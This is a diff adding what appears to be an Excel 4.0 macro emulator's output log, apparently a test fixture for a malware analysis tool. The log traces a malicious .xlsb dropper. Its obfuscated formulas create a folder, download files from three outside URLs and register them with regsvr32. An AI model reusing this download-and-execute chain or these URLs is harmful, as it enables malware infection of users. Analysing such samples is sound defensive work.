@@ -1,0 +1,37 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: EORF!E1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: EORF!E1
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY()
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(o,Buk2!G3)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(=,Buk3!B7)
+XLM:E7                                           , FullEvaluation    , FORMULA()
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(A,Buk4!C2)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(L,Buk5!H11)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY()
+XLM:E7                                           , FullEvaluation    , FORMULA(e,Buk6!J2)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(C,Buk7!G12)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY(r,Buk8!B13)
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY("CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Datop"",0)",E18)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Datop",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""t""&""t""&""p""&""s""&""://thomson-news.com/4oI5Ucnk/hg.html "",""C:\Datop\besta.ocx"",0,0)",E20)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://thomson-news.com/4oI5Ucnk/hg.html ","C:\Datop\besta.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""t""&""t""&""p""&""s://sannysuharli.com/RBBXZYm2cb/df.html "",""C:\Datop\bestb.ocx"",0,0)",E22)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://sannysuharli.com/RBBXZYm2cb/df.html ","C:\Datop\bestb.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA.ARRAY("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""t""&""t""&""p""&""s""&""://mindjapan.com/3TYARpeQjeo/df.html "",""C:\Datop\bestc.ocx"",0,0)",E24)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://mindjapan.com/3TYARpeQjeo/df.html ","C:\Datop\bestc.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\besta.ocx"",0,5)",E26)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\besta.ocx",0,5) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\bestb.ocx"",0,5)",E28)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\bestb.ocx",0,5) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""regsvr32"",""C:\Datop\bestc.ocx"",0,5)",E30)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","regsvr32","C:\Datop\bestc.ocx",0,5) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("RETURN()",E34)
+XLM:E7                                           , FullEvaluation    , true
+XLM:E18                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Datop",0)
+XLM:E20                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://thomson-news.com/4oI5Ucnk/hg.html ","C:\Datop\besta.ocx",0,0)
+XLM:E22                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://sannysuharli.com/RBBXZYm2cb/df.html ","C:\Datop\bestb.ocx",0,0)
+XLM:E24                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://mindjapan.com/3TYARpeQjeo/df.html ","C:\Datop\bestc.ocx",0,0)
+XLM:E26                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\besta.ocx",0,5)
+XLM:E28                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\bestb.ocx",0,5)
+XLM:E30                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","regsvr32","C:\Datop\bestc.ocx",0,5)
+XLM:E34                                          , FullEvaluation    , RETURN()
